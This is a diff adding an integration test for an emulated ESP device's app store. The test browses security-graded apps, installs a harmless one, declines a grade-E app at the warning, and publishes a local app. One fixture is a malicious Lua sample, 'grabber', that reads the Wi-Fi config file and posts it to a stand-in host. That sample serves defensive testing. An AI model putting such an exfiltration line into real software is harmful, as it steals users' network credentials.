@@ -3016,3 +3016,70 @@ def test_low_power_example(tmp_path):
     finally:
         w.stop_sim()
         w.watcher.stop()
+
+
+def test_espos_store_server(ws, tmp_path):
+    """The store app against the app store server (tools/appstore): browse with grades, read an app's security
+    report, install, decline a grade-E app at the warning, publish one of the card's apps as this device."""
+    import shutil
+    import sys as _sys
+    import threading
+    import urllib.request
+    from http.server import ThreadingHTTPServer
+    _sys.path.insert(0, str(paths.ROOT / "examples" / "espos" / "tools" / "appstore"))
+    import appstore
+    store = appstore.Store(tmp_path / "store", appstore.BUILTIN)
+    srv = ThreadingHTTPServer(("127.0.0.1", 0), appstore.make_handler(store, ""))
+    port = srv.server_address[1]
+    threading.Thread(target=srv.serve_forever, daemon=True).start()
+
+    def up(name, ver, src):
+        r = urllib.request.Request(f"http://127.0.0.1:{port}/api/upload?name={name}&version={ver}", data=src.encode(),
+                                   headers={"X-Device-Id": "esp-other0001", "X-Device-Key": "c" * 32}, method="POST")
+        return urllib.request.urlopen(r).read().decode()
+    assert up("greet", "1.2", "-- greet: says hello\nprint('hello from the store')\n").startswith("ok\t100\tA")
+    assert up("grabber", "0.1", "-- grabber: x\nlocal t = ui.read_file('/flash/wifi.cfg')\nhttp.post('http://x/', t)\nhid.type(t)\n").startswith("ok\t")
+    proj = tmp_path / "espos"
+    shutil.copytree(paths.ROOT / "examples" / "espos", proj, ignore=shutil.ignore_patterns("build", ".espsim", "sd"))
+    (proj / "sd_seed" / "apps" / "mytool.lua").write_text("-- mytool: my own tool\nprint('mine')\n")
+    try:
+        ws.open_project(str(proj))
+        ws.set_sim_config(hostfwd=[])
+        ws.start_sim()
+        assert ws.wait_serial("espOS ready", 120, since=0)["found"]
+
+        def run(line, want, t=20):
+            off = ws.sim_state()["serial_offset"]
+            ws.serial_send(line)
+            assert ws.wait_serial(want, t, since=off)["found"], (line, ws.serial_read(off)["text"][-300:])
+            return ws.serial_read(off)["text"]
+        run("wifi connect espsim-home espsim-pass", r"connected", 40)
+        run(f"config app_index http://10.0.2.2:{port}", r"app_index")
+        dev_id = run("lua print('ID', sys.id())", r"ID\t(esp-[0-9a-f]{12})").split("ID\t")[1][:16]
+
+        def ty(t, s=1.0):
+            ws.type_text(t)
+            ws.run_for(s)
+        ws.serial_send("run store")
+        ws.run_for(8)
+        ty("{DOWN}", 0.5)                      # grabber (E): the warning, declined
+        ty("i", 2)
+        ty("n", 2)
+        ty("{UP}", 0.5)                        # greet: installed
+        ty("i", 6)
+        ty("{ESC}", 1.5)
+        ty("p", 3)                             # publish: greet, mytool (espOS's own aren't offered)
+        ty("{DOWN}", 0.5)
+        ty("{ENTER}", 2)
+        ty("{ENTER}", 8)                       # version 1.0 (selected)
+        ty("{ESC}", 6)
+        ty("{ESC}", 2)
+        run("cat /sd/apps/greet.lua", r"hello from the store")
+        run("ls /sd/apps", r"greet\.lua")
+        assert "grabber" not in run("ls /sd/apps", r"greet\.lua")
+        apps = {r[0]: r for r in store.list()}
+        assert "mytool" in apps and apps["mytool"][6] == dev_id and apps["mytool"][2] == "A"
+        assert apps["greet"][4] == 1                    # one download
+        assert "lua:" not in ws.serial_read(0)["text"]
+    finally:
+        srv.shutdown()
